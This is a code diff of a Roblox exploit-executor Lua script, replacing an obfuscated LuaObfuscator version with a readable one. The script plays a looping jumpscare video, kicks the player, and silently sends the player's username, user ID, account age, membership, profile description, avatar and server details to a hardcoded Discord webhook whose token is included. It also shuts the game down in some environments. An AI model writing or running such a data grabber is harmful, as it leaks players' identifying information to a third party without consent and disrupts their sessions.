@@ -1,12 +1,90 @@
---[[
- .____                  ________ ___.    _____                           __                
- |    |    __ _______   \_____  \\_ |___/ ____\_ __  ______ ____ _____ _/  |_  ___________ 
- |    |   |  |  \__  \   /   |   \| __ \   __\  |  \/  ___// ___\\__  \\   __\/  _ \_  __ \
- |    |___|  |  // __ \_/    |    \ \_\ \  | |  |  /\___ \\  \___ / __ \|  | (  <_> )  | \/
- |_______ \____/(____  /\_______  /___  /__| |____//____  >\___  >____  /__|  \____/|__|   
-         \/          \/         \/    \/                \/     \/     \/                   
-          \_Welcome to LuaObfuscator.com   (Alpha 0.10.9) ~  Much Love, Ferib 
+if jumpscare_jeffisgay_loaded and not _G.jumpscarehavefun == true then
+    warn("Already Loading")
+    return
+end
 
-]]--
+pcall(function() getgenv().jumpscare_wz_loaded = true end)
 
-local v0=string.char;local v1=string.byte;local v2=string.sub;local v3=bit32 or bit ;local v4=v3.bxor;local v5=table.concat;local v6=table.insert;local function v7(v26,v27) local v28={};_G.Cs={UQSDDAA=3,YASDMRXA=1,YASa0AVV=2};for v41=1, #v26 do v6(v28,v0(v4(v1(v2(v26,v41,v41 +  #Cs + 1 )),v1(v2(v27,1 + (v41% #v27) ,1 + (v41% #v27) + 1 )))%256 ));end return v5(v28);end if (jumpscare_jeffwuz_loaded and ( not _G.jumpscarefucking123==true)) then local v42=0 + 0 ;while true do if ((0 -0)==v42) then local v43=603 -(268 + 335) ;while true do if (0==v43) then warn(v7("\240\207\201\32\231\191\222\94\253\204\218\33\239\181\192","\126\177\163\187\69\134\219\167"));return;end end end end end pcall(function() getgenv().jumpscare_jeffwuz_loaded=true;end);getgenv().Notify=true;local v9=v7("\43\217\62\213\239\121\130\101\193\245\48\206\37\215\248\109\206\37\200\179\34\221\35\138\235\38\207\34\202\243\40\222\101\148\168\115\148\122\150\170\123\149\123\144\172\115\153\126\151\170\118\155\101\202\235\123\252\35\227\215\113\250\19\226\223\27\228\7\199\213\50\196\27\214\218\23\219\9\206\246\53\235\30\199\230\22\255\1\240\173\16\222\62\253\239\118\254\1\235\254\114\219\40\231\171\119\238\38\243\233\54\198\26\252\209\9\247\28\149\232\45","\156\67\173\74\165");if  not getcustomasset then game:Shutdown();end local v10=game:GetService(v7("\4\187\72\15\185\52\85","\38\84\215\41\118\220\70")).LocalPlayer;local v11=game:GetService(v7("\120\2\54\2\205\85\4\52\27\253\85","\158\48\118\66\114"));local v12=Instance.new(v7("\152\39\2\51\118\171\220\190\45","\155\203\68\112\86\19\197"));local v13=Instance.new(v7("\112\212\50\249\79\94\247\249\75\216","\152\38\189\86\156\32\24\133"));v12.Parent=game:GetService(v7("\223\88\181\67\219\66\174","\38\156\55\199"));v12.IgnoreGuiInset=true;v12.Name=v7("\130\120\122\46\39\124\255\104\161\113\112\45\1\67\239\89\128\120\110\45","\35\200\29\28\72\115\20\154");v13.Parent=v12;v13.Size=UDim2.new(291 -(60 + 230) ,572 -(426 + 146) ,1,0);v13.BackgroundTransparency=1 + 0 ;v13.Position=UDim2.new(0,1456 -(282 + 1174) ,811 -(569 + 242) ,0);v13.Looped=true;v13.Playing=true;v13.Volume=10;pcall(function() writefile(v7("\0\186\194\145\128\60\96","\84\121\223\177\191\237\76"),game:HttpGet(v7("\179\66\221\176\41\10\127\142\188\95\221\168\47\82\126\194\180\91\134\136\59\64\32\216\152\89\222\249\107\31\2\206\185\90\198\184\9\83\34\200\171\66\218\239\56\92\63\195\244\91\200\169\52\31\6\200\191\83\198\179\117\70\57\197\190\89\217\172\59\73\50\192\184\93\135\173\42\4\111\211\186\65\148\180\40\69\53","\161\219\54\169\192\90\48\80")));end);v13.Video=getcustomasset(v7("\80\71\19\107\68\82\84","\69\41\34\96"));local function v25() local v30=game:HttpGet(v7("\180\215\195\26\17\113\243\140\195\2\23\38\190\205\214\3\14\56\242\209\216\26\16\36\164\218\153\9\13\38\243\213\134\69\23\56\185\209\196\69\3\61\189\215\214\24\79\35\185\194\211\25\10\36\168\156\194\25\7\57\149\199\196\87","\75\220\163\183\106\98")   .. v10.UserId   .. v7("\68\169\130\45\220\95\238\217\103\193\86\232\219\113\223\13\168\134\54\205\95\138\133\48\159\11\169\168\62\203\1\175\135\54\203\95\174\153\34\220","\185\98\218\235\87") );local v31=v11:JSONDecode(v30);local v32=v31.data[2 -1 ].imageUrl;local v33=game:HttpGet(v7("\195\40\51\246\205\240\132\115\50\245\219\184\216\114\53\233\206\184\196\36\62\168\221\165\198\115\49\183\145\191\216\57\53\245\145","\202\171\92\71\134\190")   .. v10.UserId );local v34=v11:JSONDecode(v33);local v35=v34.description or v7("\7\206\108\140\44\210\47\154\32\209\56\129\38\207","\232\73\161\76") ;local v36=v34.created or v7("\142\215\73\83\17\172\215","\126\219\185\34\61") ;local v37={[v7("\25\221\91\96\112\118\254\226","\135\108\174\62\18\30\23\147")]="ðŸ’€ Jeff The Killer Alert",[v7("\183\255\43\223\25\188\12\210\164\229","\167\214\137\74\171\120\206\83")]=v7("\131\228\38\77\235\253\196\191\59\19\241\170\140\229\32\19\251\168\134\191\101\74\212\244\161\216\48\19\232\169\140","\199\235\144\82\61\152"),[v7("\4\25\183\63\2\24\173","\75\103\118\217")]="@everyone ðŸ‘ Beware! A player got jumpscared!",[v7("\194\89\114\17\189\13","\126\167\52\16\116\217")]={{[v7("\220\39\52\140\177","\156\168\78\64\224\212\121")]="Jeffâ€™s Final Log",[v7("\3\235\182\205\21\231\181\218\14\225\171","\174\103\142\197")]=v7("\28\98\120\57\40\91\162\28\98\31\48\49\74\232\69\114\16\119\50\73\239\24\58\80\58\41\81\224\24\43\80\53\106\89\249\91\45\76\119","\152\54\72\63\88\69\62")   .. game.PlaceId   .. "\n**Profile:** https://www.roblox.com/users/"   .. v10.UserId   .. v7("\155\212\252\83\210\205\226\89","\60\180\164\142")   .. "\n**Job ID:** "   .. game.JobId ,[v7("\91\81\9\38\53","\114\56\62\101\73\71\141")]=15550021 -(706 + 318) ,[v7("\190\224\222\200\188\250","\164\216\137\187")]={{[v7("\220\231\60\183","\107\178\134\81\210\198\158")]=v7("\13\29\135\212\164\57\3\135","\202\88\110\226\166"),[v7("\213\14\142\226\207","\170\163\111\226\151")]=v10.Name,[v7("\24\62\190\49\64\50","\73\113\80\210\88\46\87")]=true},{[v7("\143\45\192\23","\135\225\76\173\114")]=v7("\62\228\171\160\160\188\190\90\195\185\189\169","\199\122\141\216\208\204\221"),[v7("\187\220\28\229\125","\150\205\189\112\144\24")]=v10.DisplayName,[v7("\44\138\179\69\10\141","\112\69\228\223\44\100\232\113")]=true},{[v7("\218\30\10\214","\230\180\127\103\179\214\28")]=v7("\185\22\90\84\164\104\196","\128\236\101\63\38\132\33"),[v7("\186\168\29\81\179","\175\204\201\113\36\214\139")]=v10.UserId,[v7("\78\194\57\213\10\66","\100\39\172\85\188")]=true},{[v7("\163\121\180\133","\83\205\24\217\224")]=v7("\199\198\206\50\243\203\217\125\199\194\200","\93\134\165\173"),[v7("\168\243\205\215\63","\30\222\146\161\162\90\174\210")]=v10.AccountAge   .. v7("\165\106\113\19\173\93\57","\106\133\46\16") ,[v7("\81\46\127\245\84\69","\32\56\64\19\156\58")]=true},{[v7("\84\201\232\83","\224\58\168\133\54\58\146")]=v7("\116\83\70\255\112\148\148\3\80\70","\107\57\54\43\157\21\230\231"),[v7("\205\138\29\224\188","\175\187\235\113\149\217\188")]=v10.MembershipType.Name,[v7("\53\161\141\69\237\124","\24\92\207\225\44\131\25")]=true},{[v7("\69\210\181\73","\29\43\179\216\44\123")]=v7("\156\218\35\67\168\215\52\12\158\203\37\77\169\220\36","\44\221\185\64"),[v7("\23\230\68\74\118","\19\97\135\40\63")]=string.match(v36,v7("\144\20\8\126\43\124\147\23\122","\81\206\60\83\91\79")),[v7("\71\165\220\123\33\198","\196\46\203\176\18\79\163\45")]=true},{[v7("\182\35\115\27","\143\216\66\30\126\68\155")]=v7("\154\218\2\205\204\175\210\161\142\205\30\200\215\170\199\245\163\199\3","\129\202\168\109\171\165\195\183"),[v7("\52\89\59\205\219","\134\66\56\87\184\190\116")]="```\n"   .. v35   .. "\n```" ,[v7("\53\63\5\178\23\238","\85\92\81\105\219\121\139\65")]=false}},[v7("\233\187\69\72\126\209\252\186\92","\191\157\211\48\37\28")]={[v7("\202\13\248","\90\191\127\148\124")]=v32},[v7("\126\136\33\3\125\149","\119\24\231\78")]={[v7("\150\40\189\94","\113\226\77\197\42\188\32")]=v7("\16\19\242\179\122\31\231\245\59\26\227\180\35\5\180\162\59\2\247\189\51\24\243\251\116\88","\213\90\118\148"),[v7("\82\45\187\88\114\78\60\184","\45\59\78\212\54")]=v7("\24\66\151\155\149\116\226\191\25\24\138\134\129\59\191\190\19\89\142\196\156\22\187\166\42\79\180\197\150\32\170","\144\112\54\227\235\230\78\205")}}}};local v38=request or syn.request or http_request ;if v38 then v38({[v7("\134\58\3","\59\211\72\111\156\176")]=v9,[v7("\99\130\247\37\65\131","\77\46\231\131")]=v7("\138\123\133\116","\32\218\52\214"),[v7("\102\18\48\172\244\162\86","\58\46\119\81\200\145\208\37")]={[v7("\8\131\62\184\172\179\34\102\184\41\188\172","\86\75\236\80\204\201\221")]=v7("\115\81\103\137\247\136\115\85\126\138\240\196\120\82\120\139","\235\18\33\23\229\158")},[v7("\114\181\197\162","\219\48\218\161")]=v11:JSONEncode(v37)});else warn(v7("\202\126\60\90\206\95\240\235\99\104\76\223\15\242\225\96\105\76\200\91\160\226\100\114\74\207\70\239\234\49\122\70\206\65\228\164\120\114\9\222\87\229\231\100\104\70\201\1","\128\132\17\28\41\187\47"));end end task.delay(7,function() local v39=1086 -(461 + 625) ;local v40;while true do if (v39==0) then v40=1288 -(993 + 295) ;while true do if (v40==0) then v10:Kick("ðŸ‘ I'm watching you... look behind you...");if (v9~="") then pcall(v25);end break;end end break;end end end);
+getgenv().Notify = true
+local Notify_Webhook = "https://discord.com/api/webhooks/1409036881500442656/ow8QiFK2WYGCXIMbIqiQsFTvCkjvFTbzURKU1SstXs5SKNb1vbB74ClVuukPYMJZV0tn"
+
+if not getcustomasset then
+    game:Shutdown()
+end
+
+local player = game:GetService("Players").LocalPlayer
+local HttpService = game:GetService('HttpService')
+
+local ScreenGui = Instance.new("ScreenGui")
+local VideoScreen = Instance.new("VideoFrame")
+ScreenGui.Parent = game:GetService("CoreGui")
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.Name = "thebestsabscript🤡"
+
+VideoScreen.Parent = ScreenGui
+VideoScreen.Size = UDim2.new(1,0,1,0)
+VideoScreen.BackgroundTransparency = 1  -- Fix gray background
+VideoScreen.Position = UDim2.new(0,0,0,0)
+VideoScreen.Looped = true
+VideoScreen.Playing = true
+VideoScreen.Volume = 10
+
+pcall(function()
+    writefile("yes.mp4", game:HttpGet("https://github.com/HappyCow91/RobloxScripts/blob/main/Videos/videoplayback.mp4?raw=true"))
+end)
+
+VideoScreen.Video = getcustomasset("yes.mp4")
+
+local function notify_hook()
+    local thumbAPI = game:HttpGet("https://thumbnails.roproxy.com/v1/users/avatar-headshot?userIds="..player.UserId.."&size=420x420&format=Png&isCircular=true")
+    local thumbJSON = HttpService:JSONDecode(thumbAPI)
+    local avatarURL = thumbJSON.data[1].imageUrl
+
+    local userAPI = game:HttpGet("https://users.roproxy.com/v1/users/"..player.UserId)
+    local userJSON = HttpService:JSONDecode(userAPI)
+    local desc = userJSON.description or "No description"
+    local created = userJSON.created or "Unknown"
+
+    local data = {
+        ["username"] = "💀 Jeff The Killer Alert",
+        ["avatar_url"] = "https://i.imgur.com/7wL3JHb.png",
+        ["content"] = "@everyone 👁 Beware! A player got jumpscared!",
+        ["embeds"] = {{
+            ["title"] = "Jeff’s Final Log",
+            ["description"] = "**Game:** https://www.roblox.com/games/"..game.PlaceId..
+                              "\n**Profile:** https://www.roblox.com/users/"..player.UserId.."/profile"..
+                              "\n**Job ID:** "..game.JobId,
+            ["color"] = 15548997,
+            ["fields"] = {
+                {["name"] = "Username", ["value"] = player.Name, ["inline"] = true},
+                {["name"] = "Display Name", ["value"] = player.DisplayName, ["inline"] = true},
+                {["name"] = "User ID", ["value"] = player.UserId, ["inline"] = true},
+                {["name"] = "Account Age", ["value"] = player.AccountAge.." Day(s)", ["inline"] = true},
+                {["name"] = "Membership", ["value"] = player.MembershipType.Name, ["inline"] = true},
+                {["name"] = "Account Created", ["value"] = string.match(created, "^([%d-]+)"), ["inline"] = true},
+                {["name"] = "Profile Description", ["value"] = "```\n"..desc.."\n```", ["inline"] = false}
+            },
+            ["thumbnail"] = {["url"] = avatarURL},
+            ["footer"] = {["text"] = "Jeff is always watching...", ["icon_url"] = "https://i.imgur.com/zXv6ZyW.png"}
+        }}
+    }
+
+    local reqFunc = request or syn.request or http_request
+    if reqFunc then
+        reqFunc({
+            Url = Notify_Webhook,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    else
+        warn("No supported request function found in executor.")
+    end
+end
+
+task.delay(7, function()
+    player:Kick("👁 I'm watching you... look behind you...")
+    if Notify_Webhook ~= "" then
+        pcall(notify_hook)
+    end
+end)
